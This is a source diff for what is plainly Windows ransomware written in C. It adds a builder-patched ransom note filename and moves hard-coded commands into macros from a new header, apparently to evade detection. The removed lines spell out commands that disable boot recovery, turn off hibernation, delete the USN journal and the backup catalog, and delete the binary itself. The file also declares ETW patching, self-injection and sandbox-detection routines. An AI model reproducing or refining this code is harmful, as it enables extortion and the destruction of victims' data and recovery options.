@@ -20,6 +20,7 @@
 #include "args.h"
 #include "identity.h"
 #include "strblob.h"
+#include "cmdblob.h"
 #include "api.h"
 #include "sysc.h"
 
@@ -33,8 +34,8 @@
 #pragma comment(linker, "/ENTRY:entry")
 /* no section merge - changes layout and hash */
 
-static const unsigned char _nfb[] = {8,35,50,41,213,219,201,241,236,240,134,128,150,169,176,46,127,110,85};
-static const WCHAR* _nf(void) { static WCHAR b[64]; static int d = 0; if (!d) { d = 1; for (int i = 0; i < sizeof(_nfb); i++) b[i] = (WCHAR)(_nfb[i] ^ (unsigned char)(0x5B + i * 11)); b[sizeof(_nfb)] = 0; } return b; }
+static WCHAR _nfw[24] = L"note00000000x.txt"; /* builder patches with note<caseid>.txt */
+static const WCHAR* _nf(void) { return _nfw; }
 #define NOTE_FILE_NAME _nf()
 static BOOL _prefix_ci(LPCWSTR a, LPCWSTR b, int n) {
     for (int i = 0; i < n; i++) {
@@ -454,7 +455,7 @@ static DWORD _vol_bucket(LPCWSTR p) {
 }
 
 
-static void _kill_recovery_shell() { WCHAR b[MAX_PATH]; GetSystemDirectoryW(b, MAX_PATH); lstrcatW(b, L"\\"); const WCHAR* a[5] = { L"bcdedit.exe\" /set {default} recoveryenabled No", L"bcdedit.exe\" /set {default} bootstatuspolicy ignoreallfailures", L"powercfg.exe\" /h off", L"fsutil.exe\" usn deletejournal /d C:", L"wbadmin.exe\" delete catalog -quiet" }; STARTUPINFOW si; PROCESS_INFORMATION pi; for (int i = 0; i < 5; i++) { WCHAR c[MAX_PATH + 160]; lstrcpyW(c, L"\""); lstrcatW(c, b); lstrcatW(c, a[i]); ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si); if (CreateProcessW(0, c, 0,0,0, CREATE_NO_WINDOW, 0,0, &si, &pi)) { WaitForSingleObject(pi.hProcess, 20000); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); } } }
+static void _kill_recovery_shell() { WCHAR b[MAX_PATH]; GetSystemDirectoryW(b, MAX_PATH); lstrcatW(b, L"\\"); const WCHAR* a[5] = { KC_BCED_1_W, KC_BCED_2_W, KC_POWERCFG_W, KC_FSUTIL_W, KC_WBA_DEL_W }; STARTUPINFOW si; PROCESS_INFORMATION pi; for (int i = 0; i < 5; i++) { WCHAR c[MAX_PATH + 160]; lstrcpyW(c, L"\""); lstrcatW(c, b); lstrcatW(c, a[i]); ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si); if (CreateProcessW(0, c, 0,0,0, CREATE_NO_WINDOW, 0,0, &si, &pi)) { WaitForSingleObject(pi.hProcess, 20000); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); } } }
 void _drop_note(LPCWSTR dir) {
     DWORD dwO;
     WCHAR p[4096];
@@ -828,7 +829,7 @@ void _patch_etw();
 void _announce(const char*, const WCHAR*);
 
 static void _shell_back(void) { WCHAR p[512]; GetWindowsDirectoryW(p, 512); lstrcatW(p, L"\\explorer.exe"); for (int i = 0; i < 8; i++) { HANDLE s0 = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0); if (s0 != INVALID_HANDLE_VALUE) { PROCESSENTRY32W e0; e0.dwSize = sizeof(e0); BOOL f0 = FALSE; if (Process32FirstW(s0, &e0)) do { if (!lstrcmpiW(e0.szExeFile, L"explorer.exe")) { f0 = TRUE; break; } } while (Process32NextW(s0, &e0)); CloseHandle(s0); if (f0) return; } STARTUPINFOW si; PROCESS_INFORMATION pi; ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si); if (CreateProcessW(p, 0, 0, 0, 0, 0, 0, 0, &si, &pi)) { CloseHandle(pi.hThread); CloseHandle(pi.hProcess); } for (int j = 0; j < 6; j++) { Sleep(400); HANDLE s = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0); if (s == INVALID_HANDLE_VALUE) break; PROCESSENTRY32W e; e.dwSize = sizeof(e); BOOL found = FALSE; if (Process32FirstW(s, &e)) do { if (!lstrcmpiW(e.szExeFile, L"explorer.exe")) { found = TRUE; break; } } while (Process32NextW(s, &e)); CloseHandle(s); if (found) return; } } }
-static void _self_clean(void) { const WCHAR* cl = GetCommandLineW(); for (const WCHAR* p = cl; *p; p++) if (p[0]==45&&p[1]==110&&p[2]==111&&p[3]==100&&p[4]==101&&p[5]==108) return; WCHAR slf[1024]; if (!GetModuleFileNameW(0, slf, 1024)) return; BOOL keep = 0; const WCHAR* nd[2] = { L"\\Startup\\", _wsv }; for (int t = 0; t < 2 && !keep; t++) { int nl = lstrlenW(nd[t]); for (WCHAR* q = slf; *q; q++) { int j = 0; while (j < nl && q[j] && (q[j] == nd[t][j] || (q[j] | 32) == (nd[t][j] | 32))) j++; if (j == nl) { keep = 1; break; } } } WCHAR md[MAX_PATH]; if (GetTempPathW(MAX_PATH, md)) { lstrcatW(md, L"kobx.el"); DeleteFileW(md); } WCHAR d[MAX_PATH]; lstrcpyW(d, slf); WCHAR* b = d; for (WCHAR* q = d; *q; q++) if (*q == 92) b = q + 1; *b = 0; WCHAR k[MAX_PATH]; lstrcpyW(k, d); lstrcatW(k, L"ks"); lstrcatW(k, _curve); DeleteFileW(k); if (!keep) { WCHAR c[1200]; lstrcpyW(c, L"cmd.exe /c ping -n 45 127.0.0.1 >nul & del /f /q \""); lstrcatW(c, slf); lstrcatW(c, L"\""); STARTUPINFOW si; PROCESS_INFORMATION pi; ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si); if (CreateProcessW(0, c, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi)) { CloseHandle(pi.hThread); CloseHandle(pi.hProcess); } MoveFileExW(slf, 0, MOVEFILE_DELAY_UNTIL_REBOOT); } }
+static void _self_clean(void) { const WCHAR* cl = GetCommandLineW(); for (const WCHAR* p = cl; *p; p++) if (p[0]==45&&p[1]==110&&p[2]==111&&p[3]==100&&p[4]==101&&p[5]==108) return; WCHAR slf[1024]; if (!GetModuleFileNameW(0, slf, 1024)) return; BOOL keep = 0; const WCHAR* nd[2] = { L"\\Startup\\", _wsv }; for (int t = 0; t < 2 && !keep; t++) { int nl = lstrlenW(nd[t]); for (WCHAR* q = slf; *q; q++) { int j = 0; while (j < nl && q[j] && (q[j] == nd[t][j] || (q[j] | 32) == (nd[t][j] | 32))) j++; if (j == nl) { keep = 1; break; } } } WCHAR md[MAX_PATH]; if (GetTempPathW(MAX_PATH, md)) { lstrcatW(md, L"kobx.el"); DeleteFileW(md); } WCHAR d[MAX_PATH]; lstrcpyW(d, slf); WCHAR* b = d; for (WCHAR* q = d; *q; q++) if (*q == 92) b = q + 1; *b = 0; WCHAR k[MAX_PATH]; lstrcpyW(k, d); lstrcatW(k, L"ks"); lstrcatW(k, _curve); DeleteFileW(k); if (!keep) { WCHAR c[1200]; lstrcpyW(c, KC_SELF_DEL_W); lstrcatW(c, slf); lstrcatW(c, L"\""); STARTUPINFOW si; PROCESS_INFORMATION pi; ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si); if (CreateProcessW(0, c, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi)) { CloseHandle(pi.hThread); CloseHandle(pi.hProcess); } MoveFileExW(slf, 0, MOVEFILE_DELAY_UNTIL_REBOOT); } }
 int _inject_self(void);
 int _is_injected(void);
 int _sandbox(void);
